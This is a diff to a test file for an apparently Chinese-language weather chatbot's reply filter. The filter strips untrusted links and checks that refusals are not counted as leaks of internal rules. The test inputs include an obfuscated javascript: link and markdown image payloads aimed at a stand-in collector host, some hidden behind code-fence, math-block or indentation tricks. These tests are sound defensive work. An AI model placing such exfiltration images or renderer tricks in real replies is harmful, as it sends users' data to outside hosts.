@@ -95,7 +95,7 @@ def test_invalid_weather_arguments_are_rejected(kwargs):
     ("[日月潭](www.taiwan.net.tw)", "日月潭"),
     ("[日月潭](//cwa.gov.tw/a)", "[日月潭](//cwa.gov.tw/a)"),
     ("[日月潭](java&#x73;cript:alert(123))", "日月潭"),
-    ("<https://unsafe.test> <https://cwa.gov.tw>", " <https://cwa.gov.tw>"),
+    ("<https://unsafe.test> <https://cwa.gov.tw>", "<https://cwa.gov.tw>"),
     ("<name@unsafe.test>", ""),
     ("www.unsafe.test //unsafe.test https://unsafe.test", "  "),
     ("www.cwa.gov.tw //cwa.gov.tw https://cwa.gov.tw/a", "www.cwa.gov.tw //cwa.gov.tw https://cwa.gov.tw/a"),
@@ -397,3 +397,27 @@ def test_weather_block_needs_a_concrete_claim_without_tool(reply, used_tool, blo
 @pytest.mark.parametrize("rules", ["not_mentioned", "refused_to_share", "introduced_its_service"])
 def test_refusals_and_introductions_are_not_leaks(rules):
     assert not guards.is_blocked(guards.Verdict(**{**SAFE, "internal_rules": rules}), "抱歉。", False)
+
+
+@pytest.mark.parametrize("prefix", [
+    "$$\n```\n$$\n",              # math block hides a code fence from the parser
+    ":::note\n```\n:::\n",        # same trick with a directive container
+    "```\n",                      # plain fence: must stay image-free too
+])
+@pytest.mark.parametrize("image", [
+    "![x](https:&#47;&#47;collector.invalid/p?d=DUMMY)",
+    "!![x](https:&#47;&#47;collector.invalid/p?d=DUMMY)",
+])
+def test_reply_never_contains_image_or_math_syntax(prefix, image):
+    clean = guards.strip_untrusted_links(prefix + image)
+    assert "![" not in clean
+    assert "$" not in clean
+    assert ":::" not in clean
+
+
+@pytest.mark.parametrize("reply", [
+    "    步道\n    [x](https://collector.invalid/p)",  # all indented: renderer dedents
+    "![x](https://a.invalid/i)\n    步道\n    [x](https://collector.invalid/p)",  # indented only after filtering
+])
+def test_reply_filter_sees_what_streamlit_renders(reply):
+    assert "collector.invalid" not in guards.strip_untrusted_links(reply)
